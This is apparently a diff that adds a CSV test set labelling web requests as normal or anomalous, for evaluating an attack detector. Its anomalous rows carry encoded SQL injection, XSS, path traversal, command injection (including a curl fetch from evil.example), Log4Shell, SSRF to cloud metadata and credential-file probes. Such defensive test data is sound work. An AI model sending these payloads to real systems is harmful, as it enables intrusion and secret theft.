@@ -1,0 +1,73 @@
+expected,family,method,path,query,note
+normal,,GET,/,,home
+normal,,GET,/products,,catalogue
+normal,,GET,/products/5,,product detail
+normal,,GET,/products/8,,product detail
+normal,,GET,/products/99,,unknown product id
+normal,,GET,/search,q=monitor,search page with query
+normal,,GET,/contact,,contact page
+normal,,GET,/login,,login page
+normal,,GET,/api/search,q=gaming+laptop,search
+normal,,GET,/api/search,q=bluetooth+speaker,search
+normal,,GET,/api/search,q=ergonomic+chair,search
+normal,,GET,/api/search,q=SSD+1TB,search units
+normal,,GET,/api/search,q=iphone+15+case,search model
+normal,,GET,/api/search,q=men%27s+watch,apostrophe (possessive)
+normal,,GET,/api/search,q=%22wireless+earbuds%22,quoted phrase
+normal,,GET,/api/search,q=C%2B%2B+programming+book,plus signs
+normal,,GET,/api/search,q=headphones+under+%24100,dollar sign
+normal,,GET,/api/search,q=50%25+off,percent sign
+normal,,GET,/api/search,q=r%C3%A9sum%C3%A9+template,accents
+normal,,GET,/api/search,q=%E3%82%AB%E3%83%A1%E3%83%A9,japanese
+normal,,GET,/api/search,q=usb-c+to+hdmi+(4k),parentheses
+normal,,GET,/api/search,q=select+a+camera+for+beginners,sql word in natural text
+normal,,GET,/api/search,q=drop+shipping+headphones,sql word in natural text
+normal,,GET,/api/search,q=script+writing+laptop,html word in natural text
+normal,,GET,/api/search,q=,empty search
+normal,,GET,/api/search,q=a,single char
+normal,,GET,/products,page=2&sort=price_asc,pagination and sort
+normal,,GET,/products,category=audio&min=20&max=200,filters
+normal,,GET,/products/2,utm_source=google&utm_medium=cpc&utm_campaign=winter_sale,ad campaign params
+normal,,GET,/,fbclid=IwAR2xQv7kZb9yP1mN3cR8tL0sD4fG6hJ2kV5wX9zA1bC3dE5fG7hI9jK,facebook click id
+normal,,GET,/products,gclid=Cj0KCQiA4NWrBhD-ARIsAFCKwWt7yX2Q9vZ_bR3mP8kL1nH5jD,google click id
+normal,,GET,/products/7,ref=homepage_banner&lang=fr,navigation params
+normal,,GET,/search,q=desk+lamp&sort=rating,search page filters
+normal,,POST,/api/contact,,contact form (body not inspected)
+normal,,POST,/api/login,,failed login (body not inspected)
+normal,,GET,/api/search,q=4k+monitor+27%22,inch mark
+anomalous,sqli,GET,/api/search,q=admin%27--,sqli comment
+anomalous,sqli,GET,/api/search,q=1+OR+1%3D1,sqli unquoted tautology
+anomalous,sqli,GET,/products,id=1+UNION+ALL+SELECT+NULL%2CNULL%2Cversion()--,sqli union version
+anomalous,sqli,GET,/api/search,q=%27+AND+SLEEP(5)--+-,sqli time based mysql
+anomalous,sqli,GET,/api/search,q=1%3BSELECT+pg_sleep(5)--,sqli stacked postgres
+anomalous,sqli,GET,/api/search,q=%27%20or%20%27x%27%3D%27x,sqli percent encoded spaces
+anomalous,sqli,GET,/products,sort=price%2C(SELECT+CASE+WHEN+(1%3D1)+THEN+1+ELSE+0+END),sqli in sort parameter
+anomalous,xss,GET,/api/search,q=%3Csvg+onload%3Dalert(1)%3E,xss svg onload
+anomalous,xss,GET,/api/search,q=%22%3E%3Cscript%3Ealert(document.domain)%3C%2Fscript%3E,xss attribute breakout
+anomalous,xss,GET,/api/search,q=%3Ciframe+src%3Djavascript%3Aalert(1)%3E,xss iframe
+anomalous,xss,GET,/search,q=%3Cbody+onload%3Dalert(1)%3E,xss on search page
+anomalous,xss,GET,/products,ref=javascript%3Aalert(document.cookie),xss javascript uri in param
+anomalous,traversal,GET,/products,file=....%2F%2F....%2F%2Fetc%2Fpasswd,traversal filter bypass
+anomalous,traversal,GET,/products,page=..%252f..%252f..%252fetc%252fpasswd,traversal double encoded
+anomalous,traversal,GET,/api/search,q=..%2F..%2F..%2Fwindows%2Fsystem32%2Fdrivers%2Fetc%2Fhosts,traversal windows hosts
+anomalous,cmd_injection,GET,/api/search,q=%3Bls+-la,cmd semicolon
+anomalous,cmd_injection,GET,/api/search,q=%7Cid,cmd pipe
+anomalous,cmd_injection,GET,/api/search,q=%24(curl+http%3A%2F%2Fevil.example%2Fx.sh),cmd substitution
+anomalous,cmd_injection,GET,/products,host=127.0.0.1%26%26whoami,cmd and-and
+anomalous,other,GET,/products,redirect=%0d%0aLocation%3A+http%3A%2F%2Fevil.example,crlf header injection
+anomalous,other,GET,/api/search,q=%24%7Bjndi%3Aldap%3A%2F%2Fevil.example%2Fa%7D,log4shell jndi
+anomalous,other,GET,/products,url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F,ssrf cloud metadata
+anomalous,probe,GET,/wp-admin/,,scanner probe
+anomalous,probe,GET,/xmlrpc.php,,scanner probe
+anomalous,probe,GET,/.git/HEAD,,repository probe
+anomalous,probe,GET,/config.php.bak,,backup file probe
+anomalous,probe,GET,/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php,,known exploit path
+anomalous,probe,GET,/.aws/credentials,,cloud secret probe
+anomalous,probe,GET,/server-status,,apache status probe
+anomalous,probe,GET,/actuator/env,,spring actuator probe
+anomalous,probe,GET,/sftp-config.json,,editor secret probe (seen in production)
+anomalous,probe,GET,/.vscode/sftp.json,,editor secret probe (seen in production)
+anomalous,probe,GET,/.DS_Store,,metadata file probe
+anomalous,tampering,GET,/products/1,price=0,price tampering
+anomalous,tampering,GET,/api/search,q=laptop&role=admin,privilege parameter
+anomalous,tampering,GET,/products/-1,,negative id
